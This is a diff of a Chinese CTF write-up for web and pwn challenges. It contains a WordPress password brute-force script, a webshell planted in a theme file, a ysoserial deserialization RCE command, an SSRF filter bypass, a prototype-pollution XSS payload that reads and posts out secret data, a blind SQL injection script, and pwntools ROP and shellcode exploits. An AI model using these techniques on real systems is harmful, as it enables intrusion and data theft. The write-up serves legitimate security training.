@@ -6,17 +6,25 @@ crumb_url: "/Spark%20CTF/"
 ---
 
 # Web
+
 ## qingshu 的博客
-1.收集信息
+
+1. 收集信息
+
 首先这是一个wordpress为基础的博客，后续攻击基本在这一基础上展开
 ![](images/2026-10-23-13-13-33.png)
 首页提示我们要爆破
-2.访问默认路由获取用户
+
+2. 访问默认路由获取用户
+
 ![](images/2026-10-23-13-16-07.png)
 管理员是qingshu
-3.爆破密码
+
+3. 爆破密码
+
 ![](images/2026-10-23-15-33-05.png)
 脚本如下
+
 ```Python
 import io
 import time
@@ -37,12 +45,10 @@ HEADERS = {
     "Cookie": "wordpress_test_cookie=WP Cookie check",
 }
 
-
 def make_body(pwd):
     return "log=%s&pwd=%s&wp-submit=Log In&redirect_to=%s/wp-admin/&testcookie=1" % (
         USER, requests.utils.quote(pwd), BASE
     )
-
 
 def load_dict(path):
     for enc in ("utf-8", "gbk", "latin-1"):
@@ -54,7 +60,6 @@ def load_dict(path):
         except Exception:
             continue
     return []
-
 
 def main():
     pwd_list = load_dict(DICT)
@@ -112,21 +117,33 @@ if __name__ == "__main__":
     main()
 ```
 因为不可复用，以后还得重写
-3.登录改404
+
+3. 登录改404
+
 去到主题文件编辑器那里编辑404页
 写入一句话木马
 ![](images/2026-10-23-15-43-34.png)
-4.直接fetch拿flag
+
+4. 直接fetch拿flag
+
 ![](images/2026-10-23-15-59-00.png)
+
 ## 小雷的 vibe coding 之旅 (3)
-1.审计代码
+
+1. 审计代码
+
 题目给了源代码，进入网站，提示也很明显，CC链和密保找回明示解题路径
-2.进入admin
+
+2. 进入admin
+
 先随便注册一个账号![](images/2026-10-24-00-20-39.png)
 （不是想展示小雷是我宠物的意思）
 然后点找回密码，把url里面的账号改成admin，然后就能重置admin的密码了
-3.RCE
+
+3. RCE
+
 利用在这个版本Java反序列化会RCE的特点，用ysoserial生成对应的.ser文件（注意ysoserial不是在shell执行，不能使用shell语法，重定向这些全部失败）
+
 ```
 "C:\Program Files\Eclipse Adoptium\jdk-0.0.0.0-hotspot\bin\java.exe" -jar ysoserial-all.jar CommonsCollections6 "find / -maxdepth 3 -name "flag*" -fprint /app/static/out.txt" > payload.ser
 ```
@@ -134,27 +151,45 @@ if __name__ == "__main__":
 ![](images/2026-10-24-10-55-07.png)
 再cp出来，继续访问即可
 ![](images/2026-10-24-10-56-58.png)
+
 ## 还有谁想当管理员-next
-1.看题目
+
+1. 看题目
+
 显然，这是想让我们访问内网咯（不过要绕过waf），http://0x7f000001:8087/失败，127.x、0、0.0.0.0、localhost都不行，http://[::1]/8087成功
-2.拿flag
+
+2. 拿flag
+
 ![](images/2026-10-26-19-59-58.png)
+
 ## FLAG 怪盗团·三
-1.审计代码
+
+1. 审计代码
+
 可以发现/api/room/secret-playlist没有鉴权，直接返回答案，然后mergeParams() 将 URL 查询参数按 [ 拆键递归写入对象，存在java原型链污染漏洞（即利用一些对象的祖宗干坏事）
-2.入侵
+
+2. 入侵
+
 /report里面输入地址
+
 ```
 http://0.0.0.0/ktv/?__proto__[customHtml]=<img src=x onerror="fetch('/api/room/secret-playlist').then(r=>r.text()).then(t=>fetch('/api/danmu/send',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({sender:'hhhh',text:t})}))">
 ```
 然后自动跳转到/ktv，拿到flag
 ![](images/2026-10-29-16-25-37.png)
+
 ## Rhine Lab
-1.读题目
+
+1. 读题目
+
 档案6里面明示过滤了空白字符，引号，注释，information_schema，union等，那就只能采取次要方案。并且这里提醒了是考sql注入。
-2.探测
+
+2. 探测
+
 传id=1+1，也能检索到档案库X-002，因此存在注入，是直接拼接的。绕过的话，用mySQL.innodb_table_stats,hex字面量，performance_schema.events_statements_symmary_by_digest,接下里就是布尔盲注脚本的事了
-3.写脚本
+
+3. 写脚本
+
 ```Python
 import re
 import requests
@@ -162,7 +197,6 @@ import requests
 BASE = "http://0.0.0.0/api/archives"
 MARKER = "X-001"          
 MAX_HEX_LEN = 200000    
-
 
 def probe(condition: str, retries: int = 3) -> bool:
     payload = f"IF(id=1,IF({condition},1,-1),-1)"
@@ -175,12 +209,10 @@ def probe(condition: str, retries: int = 3) -> bool:
             pass
     return False
 
-
 def hexify(sql: str) -> str:
     return re.sub(r"'([^']*)'",
                   lambda m: "0x" + m.group(1).encode("utf-8").hex(),
                   sql)
-
 
 def blind_len(expr: str) -> int:
     if not probe(f"LENGTH(HEX(({expr})))>=1"):
@@ -197,7 +229,6 @@ def blind_len(expr: str) -> int:
             hi = mid - 1
     return lo
 
-
 def blind_hex_char(expr: str, pos: int) -> int:
     lo, hi = 0, 255
     while lo < hi:
@@ -207,7 +238,6 @@ def blind_hex_char(expr: str, pos: int) -> int:
         else:
             hi = mid - 1
     return lo
-
 
 def blind_str(expr: str) -> str:
     n = blind_len(expr)
@@ -219,7 +249,6 @@ def blind_str(expr: str) -> str:
         return raw.decode("utf-8")
     except UnicodeDecodeError:
         return raw.decode("latin-1")
-
 
 def main() -> None:
     print("Rhine Lab 布尔盲注查询器")
@@ -250,12 +279,13 @@ def main() -> None:
         except Exception as e:
             print("  错误:", e)
 
-
 if __name__ == "__main__":
     main()
 ```
 上述代码的查询语句外层嵌套其实可以不要，但既然写了就这样了
-4.注入
+
+4. 注入
+
 ![](images/2026-11-01-17-01-45.png)
 可行。
 尝试
@@ -275,14 +305,21 @@ CREATE TABLE IF NOT EXISTS `flag` . `4!@9` ( `id` INTEGER PRIMARY KEY AUTO_INCRE
 flag{***REDACTED***}
 
 # Pwn
+
 ## calc...不对，这不是2025年
-1.反编译
+
+1. 反编译
+
 可以发现是一个计算器类的，其中的edit里面调用的read_decimal没有验证输入的数字的边界，可以越界修改，存在oob
-2.ropgadget
+
+2. ropgadget
+
 ![](images/2026-11-01-20-42-15.png)
 ![](images/2026-11-01-21-10-11.png)
 工具齐全
-3.开始铺垫
+
+3. 开始铺垫
+
 ```Python
 from pwn import *
 
@@ -296,17 +333,14 @@ SYSCALL   = 0x40145b
 BINSH     = 0x402010
 SYS_EXECVE = 59
 
-
 def menu(p, choice):
     p.sendlineafter(b"> ", str(choice).encode())
-
 
 def edit(p, idx, val):
     menu(p, 1)
     p.sendlineafter(b"index: ", str(idx).encode())
     p.sendlineafter(b"value (hex): ", hex(val).encode())
     p.recvuntil(b"updated")
-
 
 def main():
     p = remote(HOST, PORT)
@@ -324,18 +358,25 @@ def main():
     p.recvuntil(b"bye")
     p.interactive()
 
-
 if __name__ == "__main__":
     main()
 ```
 运行拿到flag
+
 ## Call My Name
-1.反汇编
+
+1. 反汇编
+
 ida反汇编，显然漏洞出现在take_message函数，里面的read存在栈溢出，但关键点是只给了24字节的空间，所以还要先考虑怎么扩大能写入的空间
-2.扩大读入空间
+
+2. 扩大读入空间
+
 已知参数存放顺序为rdi，rsi，rdx，rcx，r8，r9，现在已经有rdi=0，缓冲区地址也有了，那只要改rdx就可以改变读取长度，刚好查到有gadget：pop rdx；ret，那就可以改变读取长度，跳出这个限制
-3.构造rop链
+
+3. 构造rop链
+
 注意到有一个可写入区域nameplate，那直接往里面写/bin/sh，还是用read那一套
+
 ```Python
 from pwn import *
 
@@ -363,11 +404,17 @@ p.send(b'/bin/sh\x00'); sleep(0.2)
 p.interactive()
 ```
 cat /flag拿到flag
+
 ## Shellcode;Gate
-1.反汇编读题
+
+1. 反汇编读题
+
 这是一道很精细的题目。首先他只给了15个字节的可执行缓冲区，clean函数返回的时候还只是返回到第8个字节。那么我们就只有7个字节可以用来执行，前8个字节用来写入后门
-2.编写代码
+
+2. 编写代码
+
 我们需要调用syscall来拿到shell，好消息是它自己把寄存器都清空了，除了r15（也就是存放了buf地址的寄存器），所以可以放/bin/sh\x00。（一定要有终止），后面就正常传参，不过为了节省字节只能用al，而不是rax（还好已经被清零过了）
+
 ```Python
 from pwn import *
 
@@ -383,13 +430,18 @@ p.interactive()
 ```
 这样就能拿到shell了！cat /flag
 ![](images/2026-11-07-21-49-36.png)
+
 ## 根本没有这种ELF
-1.读题
+
+1. 读题
+
 这道题它里面存在异或，所以会有指令我们看不到，此时可以用gdb来调试。（手写elf，nb）
 ![](images/2026-11-08-16-50-50.png)
 ![](images/2026-11-08-16-54-26.png)
 同时发现还有/bin/sh字符串，那美剧可以利用栈溢出漏洞了
-2.写脚本
+
+2. 写脚本
+
 ```Python
 from pwn import *
 
